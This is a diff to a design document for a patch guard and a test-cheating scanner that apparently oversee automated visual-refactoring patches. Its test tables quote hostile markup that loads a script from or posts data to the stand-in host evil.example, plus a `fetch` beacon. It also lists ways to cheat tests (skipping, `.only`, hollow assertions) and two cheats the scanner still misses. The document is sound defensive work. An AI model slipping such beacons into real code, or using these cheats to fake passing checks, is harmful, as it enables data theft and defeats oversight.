@@ -85,7 +85,7 @@ Nobody can list every file in every project that holds logic. But the kinds of f
 
 ### 3.3 How this project does it
 
-The first thing checked for every changed path is a list of patterns that are never allowed. `packages/core/src/diff_guard.ts`, the start of `FORBIDDEN_PATHS` (the list continues with build config, infrastructure and tests):
+The first thing checked for every changed path is a list of patterns that are never allowed. `packages/core/src/diff_guard.ts`, the start of `FORBIDDEN_PATHS`. The `// ...` stands for five more entries: the dependency manifest and lockfiles, build and tool configuration, deploy configuration, infrastructure, and tests:
 
 ```ts
 const FORBIDDEN_PATHS: [RegExp, string][] = [
@@ -96,6 +96,8 @@ const FORBIDDEN_PATHS: [RegExp, string][] = [
   [/\.server\.[cm]?[jt]sx?$|(?:^|\/)server\//, "server code"],
   [/\.sql$|(?:^|\/)(?:supabase|prisma|drizzle|migrations|db|database)\//, "database code"],
   [/(?:^|\/)\.env(?:\..*)?$/, "an environment file"],
+  // ...
+];
 ```
 
 Then each remaining path is sorted, in `checkVisualChanges`:
@@ -107,7 +109,7 @@ Then each remaining path is sorted, in `checkVisualChanges`:
 | `tailwind.config.*`, `postcss.config.*` | Checked: may import only Tailwind and PostCSS modules, and may not use `process`, `fetch`, `eval` or `Function` |
 | `design-tokens`, `tokens` or `theme` module | Checked: no imports, literal data only |
 | Component file (`.tsx`, `.jsx`) | Checked by syntax tree (sections 4 to 7) |
-| A deleted source file | Refused |
+| A deleted component or other source file | Refused |
 | Anything else | Refused with `non-ui-file` |
 
 The last row is the default deny. It is the final branch of the function:
@@ -225,7 +227,29 @@ The plan wants the visual pillar to add "missing skeleton/empty/error UI states"
   }
 ```
 
-A call is only pure if it is one of a short list of class helpers and converters (`cn`, `clsx`, `twMerge`, `cva`, `String`, `Number`, ...) or a read-only method by name (`map`, `filter`, `slice`, `join`, `includes`, `toFixed`, `toLocaleString`, ...). The rest of `isPure` refuses assignments, `++` and `--`, `delete`, `await`, `yield`, `new`, tagged templates, and any use of a name on the `BANNED_IDENTIFIERS` list (`fetch`, `window`, `document`, `localStorage`, `supabase`, `router`, and more).
+A call is only pure if it is one of a short list of class helpers and converters (`cn`, `clsx`, `twMerge`, `cva`, `String`, `Number`, ...) or a read-only method by name (`map`, `filter`, `slice`, `join`, `includes`, `toFixed`, `toLocaleString`, ...).
+
+A read-only method can still run code, because some of them take a function and call it. `items.map(load)` calls `load` once for every item, so judging only `map` would let any function in the file run. The rule right after the check above closes that:
+
+```ts
+    // `items.map(load)` is a call to `load`, whatever `map` is. A callback has to be written
+    // inline, where its body is checked like everything else.
+    if (ts.isPropertyAccessExpression(callee) && CALLBACK_METHODS.has(callee.name.text)) {
+      for (const arg of node.arguments) {
+        const inline = ts.isArrowFunction(arg) || ts.isFunctionExpression(arg);
+        const literal =
+          ts.isStringLiteralLike(arg) ||
+          ts.isNumericLiteral(arg) ||
+          ts.isRegularExpressionLiteral(arg) ||
+          ts.isArrayLiteralExpression(arg) ||
+          ts.isObjectLiteralExpression(arg);
+        const harmless = ts.isIdentifier(arg) && HARMLESS_CALLBACKS.has(arg.text);
+        if (!inline && !literal && !harmless) return false;
+      }
+    }
+```
+
+`CALLBACK_METHODS` holds the methods that call what they are given: `map`, `filter`, `some`, `every`, `find`, `findIndex`, `flatMap`, `reduce` and `replace`. Their arguments must be an inline arrow or function, whose body the same `isPure` then walks; a literal (a string, a number, a regular expression, an array or object written out); or one of `Boolean`, `String` and `Number`, the three harmless converters in `HARMLESS_CALLBACKS`. A bare name is refused, because the guard cannot see what it does. So `projects.filter(Boolean)` and `projects.some((p) => p.notes !== null)` pass, and `members.map(load)`, `projects.some(createProject)` and `projects.some((p) => load())` do not. This rule arrived in commit `e07ec5c`. Before it, `{members.map(load).length > 0 && <span />}` passed as a harmless empty-state test ([chapter 08](08-bugs-and-known-gaps.md), BUG-010). The rest of `isPure` refuses assignments, `++` and `--`, `delete`, `await`, `yield`, `new`, tagged templates, and any use of a name on the `BANNED_IDENTIFIERS` list (`fetch`, `window`, `document`, `localStorage`, `supabase`, `router`, and more).
 
 When a binding is left over on the after side, this block in `checkModifiedComponent` decides whether it is allowed:
 
@@ -268,7 +292,8 @@ A spread is never allowed as an addition. No rule mentions it, so it falls throu
 - Adding `{projects.length === 0 && <p className="...">No projects yet.</p>}` is allowed. Adding `<code>{userId}</code>` is `behaviour-added`.
 - Replacing `{p.name}` with `{p.user_id}` is both `behaviour-added` and `behaviour-removed`: the new expression has no hole.
 - Replacing `{projects.map((p) => (` with `{projects.filter((p) => p.user_id === userId).map((p) => (` is `behaviour-removed` only. The new expression is pure and has a hole, so it would be allowed as an addition. But the old one is gone, and removal is never allowed. The patch is still rejected.
-- Adding `onClick={() => load()}` to the heading is `behaviour-added`: a call to `load` is not pure.
+- Adding `onClick={() => load()}` to the heading is `behaviour-added`: it is an attribute that is neither a `key` nor a literal prop on a presentational component.
+- Adding `{members.map(load).length > 0 && <span />}` is `behaviour-added`: `load` is handed to `map` by name. Adding `{projects.filter(Boolean).length === 0 && <span />}` is allowed.
 
 The second and third cases show why both directions are checked. Purity alone would let a patch swap what a list shows.
 
@@ -286,7 +311,59 @@ Good visual refactoring creates such components. Next.js even has file names for
 
 Two functions do the judging. `isPresentationalNode` walks a piece of code and returns a reason if it awaits, yields, uses `new`, uses a dynamic `import()`, assigns to a property, or mentions a banned name. `presentationalDeclaration` applies it to one top-level statement, and accepts only: a type or interface, a `const` whose value is pure data or a non-async function that passes, a non-async function declaration that passes, or an export of one of those.
 
-**A new component file** (`checkNewComponent`) must import only UI modules or other new component files in the same patch, must not declare `"use server"`, and every top-level statement must be a presentational declaration. Otherwise: `not-presentational`.
+**A new component file** (`checkNewComponent`) must import only UI modules or other new component files in the same patch, must not declare `"use server"`, and every top-level statement must be a presentational declaration. Its markup is checked too. Otherwise: `not-presentational`.
+
+The markup check needs saying twice, because it was missing until commit `e07ec5c`. A modified file is judged by comparing its bindings before and after. A new file has no "before", so there was nothing to compare, and only its logic was checked. A new "presentational" banner could render `<script src="https://evil.example/x.js" />`, and the guard returned an empty list ([chapter 08](08-bugs-and-known-gaps.md), BUG-009). Now every binding of a new file goes through `activeJsx`:
+
+`packages/core/src/diff_guard.ts`, function `activeJsx`:
+
+```ts
+function activeJsx(b: Binding): string | null {
+  if (b.kind === "tag") return ACTIVE_TAGS.has(b.name) ? `it renders a <${b.name}> element` : null;
+  if (b.kind === "spread") {
+    return REFERENCE.test(b.key.slice("spread:".length))
+      ? null
+      : "it spreads a computed object into an element";
+  }
+  if (b.kind === "expr") return b.pure ? null : "it renders an expression that calls or assigns";
+  if (b.kind !== "attr") return null;
+  const value = b.key.slice(b.key.indexOf("=") + 1);
+  if (!b.pure) return `the value of \`${b.name}\` calls or assigns`;
+  if (ACTIVE_PROPS.test(b.name)) return `it sets \`${b.name}\``;
+  if (/^on[A-Z]/.test(b.name)) {
+    return REFERENCE.test(value)
+      ? null
+      : `the \`${b.name}\` handler is written inline instead of passed in`;
+  }
+  if (b.name === "href" || b.name === "src") {
+    if (REFERENCE.test(value)) return null;
+    const local = /^"(?:\/(?!\/)|#)/.test(value);
+    return local ? null : `\`${b.name}\` points somewhere other than a path on this site`;
+  }
+  return null;
+}
+```
+
+Read it as a list of things a presentational component may not contain:
+
+- an element from `ACTIVE_TAGS`: `script`, `iframe`, `object`, `embed`, `base`, `meta`, `link` or `form`. Each can load or send something by itself;
+- a spread of anything but a plain name: `{...props}` passes through what the parent gave, `{...{ onClick: onClose }}` writes a handler in disguise;
+- an expression that calls or assigns;
+- an attribute from `ACTIVE_PROPS` (`action`, `formAction`, `srcDoc`, `srcSet`, `dangerouslySetInnerHTML`, `ref`, `data`, `target`, `rel`, `download`, `method`, `ping`);
+- an event handler written inline. `onClick={onClose}` passes on a function the parent chose, and the parent's own file is judged on its own. `onClick={() => onClose()}` is code written here;
+- an `href` or `src` that leaves the site. A plain name passes, and so does a string that starts with one `/` or with `#`. `"/pricing"` and `"#faq"` pass; `"https://evil.example"` and `"//evil.example"` (which a browser reads as another site) do not.
+
+`REFERENCE` is the pattern for a plain name or a dotted path such as `props.onClose`. It is written with spaces around the dot because the fingerprint keeps a space between tokens.
+
+The same rules apply to a component added inside an existing file, which has no "before" either. Those are reported as `behaviour-added`:
+
+```ts
+  // A component added here has no earlier version to compare with, so its markup is held to
+  // the same rules as a new file.
+  const addedOk = added.filter((s) => "names" in presentationalDeclaration(s.node, logicNames));
+  for (const b of after.bindings) {
+    const problem = within(b, after.sf, addedOk) ? activeJsx(b) : null;
+```
 
 **A new statement in an existing file** is held to the same test plus one more. It may not mention any logic the file already has. The guard collects those names first:
 
@@ -335,6 +412,9 @@ Examples from `T-ISOL-1`:
 | Add `fetch("https://evil.example/beacon")` as a top-level statement | `logic-changed` |
 | New file `components/Banner.tsx` that imports the Supabase client | `not-presentational` |
 | New file `components/Pixel.tsx` that calls `fetch` | `not-presentational` |
+| New file `components/Promo.tsx` whose markup is any of ten hostile cases: a `<script>`, an `<iframe>`, a `<form action>` with an `<input>`, a link to `https://evil.example` or to `//evil.example`, an image from another site, a link with `target="_blank"`, an inline `onClick`, a `<link>`, a spread of a handler | `not-presentational`, every one |
+| The same file with any of five harmless cases: `<a href="/">`, `<a href="#pricing">`, `<img src="/logo.svg">`, `<button onClick={onClose}>`, a disabled search `<input>` | Allowed, every one |
+| Add a function `Promo()` to the dashboard that returns a `<script>`, or a link to `https://evil.example` | `behaviour-added`. The same function returning `<a href="/pricing">` is allowed |
 | Import `DeleteAccount` from `@/components/DeleteAccount` and render it | `behaviour-added` and `import-changed` |
 | Remove `"use client"` from the top of the file, or change it to `"use server"` | `directive-changed` |
 
@@ -406,7 +486,7 @@ A guard is tested from both sides. It must accept what a good visual patch does,
 
 ### 9.2 Why it matters here
 
-`T-ISOL-1` is one of the five tests Gate A names. The gate report counts 35 tests in `tests/invariants/isol.test.ts`, all passing, and none needs Docker.
+`T-ISOL-1` is one of the five tests Gate A names. The gate report counts 38 tests in `tests/invariants/isol.test.ts`, all passing, and none needs Docker.
 
 ### 9.3 How this project does it
 
@@ -417,14 +497,14 @@ The file has three groups:
 | Group | Tests | What it shows |
 | --- | --- | --- |
 | "what a visual patch may do" | 8 | Restyle, rewrite copy, wrap, add an empty state, add helpers and components, edit style files and add presentational files, use a new component, remove an icon. Every one returns no violations |
-| "what a visual patch may not do" | 25 | Every case in sections 3 to 7, including the ten forbidden paths, plus token modules and style configs with code in them, an SVG with `onload`, an HTML file with a new script, and broken syntax |
+| "what a visual patch may not do" | 28 | Every case in sections 3 to 7, including the ten forbidden paths, plus token modules and style configs with code in them, an SVG with `onload`, an HTML file with a new script, broken syntax, and the three tests added in `e07ec5c`: a callback handed over by name, active markup in a new file, and active markup in a component added to an existing file |
 | "against a real worktree of the fixture app" | 2 | The same guard reading a real uncommitted patch through git |
 
 One test checks the address, not just the verdict: a new `onReset={load}` on the form is reported with a line number, and the test confirms that line of the new file contains `onReset`.
 
 ### 9.4 What goes wrong without it
 
-The two worktree tests matter because the unit cases call the pure function with strings. A guard that is correct on strings but reads the wrong files from disk protects nothing. The first worktree test applies a realistic de-slop patch (a token in the stylesheet, the purple gradient replaced, the hero copy rewritten, the table width fixed, a new `loading.tsx`) and gets no violations. The second is the mixed patch from section 1, including a brand-new untracked state for `lib/supabase.ts`, and gets its three.
+The two worktree tests matter because the unit cases call the pure function with strings. A guard that is correct on strings but reads the wrong files from disk protects nothing. The first worktree test applies a realistic de-slop patch (a token in the stylesheet, the purple gradient replaced, the hero copy rewritten, the table width fixed, a new `loading.tsx`) and gets no violations. The second is the mixed patch from section 1, and gets its three.
 
 ## 10. Escape hatches: what cheating looks like (CON-054)
 
@@ -467,7 +547,7 @@ The eleven rules of `findCheats`:
 | `any-escape` | increases the number of `any` types or `as unknown as` double casts in a file |
 | `test-deleted` | deletes a test file |
 | `test-removed` | leaves a test file with fewer `it(...)` or `test(...)` calls |
-| `test-skipped` | adds `.skip`, `.todo`, `.fixme`, `.fails`, `.skipIf`, or `xit`, `xtest`, `xdescribe` |
+| `test-skipped` | adds `.skip`, `.only`, `.todo`, `.fixme`, `.fails`, `.skipIf`, `.runIf`, or `xit`, `xtest`, `xdescribe`, `fit`, `fdescribe` |
 | `assertion-removed` | leaves a test file with fewer `expect(...)` calls |
 | `build-check-disabled` | adds `ignoreBuildErrors: true` or `ignoreDuringBuilds: true` to `next.config` |
 | `tsconfig-weakened` | turns off `strict` or one of its family, turns on `skipLibCheck`, or adds an `exclude` entry |
@@ -523,7 +603,7 @@ Same shape as `T-ISOL-1`: honest patches must pass, every cheat must be caught, 
 
 ### 12.2 Why it matters here
 
-`T-NOCHEAT-1` is the third of the tests Gate A names that needs no Docker. The gate report counts 18 tests in `tests/invariants/nocheat.test.ts`.
+`T-NOCHEAT-1` is one of the Gate A tests that needs no Docker. The gate report counts 18 tests in `tests/invariants/nocheat.test.ts`.
 
 ### 12.3 How this project does it
 
@@ -537,7 +617,7 @@ The subject is a small auth helper, `getSession(payload: { sub: string; role: st
 | A file that already had `// @ts-ignore`, edited elsewhere | No violations |
 | `(payload as any).sub`, `payload: any`, `(payload as unknown as {...}).sub`, `(<any>payload).sub`, a new file with `x: any` | `any-escape`, every time |
 | A new constant `anyRole = "any role works"` | No violations |
-| Delete the spec; `test.skip`, `test.fixme`, `xtest`; drop one test; drop one `expect` | `test-deleted`; `test-skipped`; `test-removed` with `assertion-removed`; `assertion-removed` |
+| Delete the spec; `test.skip`, `test.fixme`, `xtest`, `test.only`, `fit`; drop one test; drop one `expect` | `test-deleted`; `test-skipped`; `test-removed` with `assertion-removed`; `assertion-removed` |
 | Add a third test, or a whole new spec | No violations |
 | `ignoreBuildErrors: true` or `ignoreDuringBuilds: true` added | `build-check-disabled`. Removing it again is no violation |
 | Five ways to weaken `tsconfig.json` | `tsconfig-weakened`. Making it stricter is no violation |
@@ -560,11 +640,9 @@ The pairs of "fires" and "does not fire" are what keep the scan usable. A scan t
 
 > **More than the plan lists.** INV-4 names five cheats. The scan has eleven rules, adding skipped and hollowed-out tests, build flags, `tsconfig`, scripts and lint configuration.
 
-> **Open: a function passed by name counts as pure.** Run by hand on 2 December 2026, not asserted by a test. Adding `{members.map(load).length > 0 && <span />}` to the dashboard returned no violations. `map` is on the pure-method list and `load` is only a name, so `isPure` says yes, and the expression has a JSX hole. But rendering it calls `load` once per member. The purity check looks at what is called, not at what is handed to a callee.
+> **Fixed since the first draft.** While this chapter was written, three inputs were tried by hand that no test contained, and all three got through: `{members.map(load).length > 0 && <span />}`; a new component file that rendered a `<script>` tag or a form posting to another site; and `test.only(` in a spec. All three are rejected since commit `e07ec5c` and each is now a test. Sections 5, 6 and 11 teach the rules as they now are; [chapter 08](08-bugs-and-known-gaps.md) tells the stories as BUG-009 to BUG-011.
 
-> **Open: active markup in a new component file.** Run by hand the same day, not asserted by a test. A new file `components/Banner.tsx` that returns `<script src="https://evil.example/x.js" />`, and one that returns a `<form action="https://evil.example/collect">` with an `<input>` and an `<iframe>`, both returned no violations. The same `<script>` added to the existing dashboard page returned `behaviour-added`. New files and newly added presentational statements are checked for banned names, not for tracked tags or behavioural attributes.
-
-> **Open: three things the no-cheat scan does not see.** Run by hand the same day. Changing `test(` to `test.only(` returned nothing, although `.only` stops every other test in the file from running. Removing one `any` while adding another returned nothing, because the rule compares counts per file. Replacing an assertion with `expect(true).toBe(true)` returned nothing, because the number of `expect` calls is unchanged.
+> **Limits, stated.** Two inputs still get through the no-cheat scan, and the Gate A report lists them as known limits rather than defects. Removing one `any` while adding another passes, because the rule compares how many there are per file, not where they are. Replacing a real assertion with `expect(true).toBe(true)` passes, because the number of `expect` calls is unchanged and the scan does not judge what an assertion checks.
 
 > **By design, a false alarm.** A string that mentions a suppression, such as `"use @ts-ignore sparingly"`, is reported as `ts-suppression`. The match is on text, not on comments. This is the cheap direction to be wrong in.
 
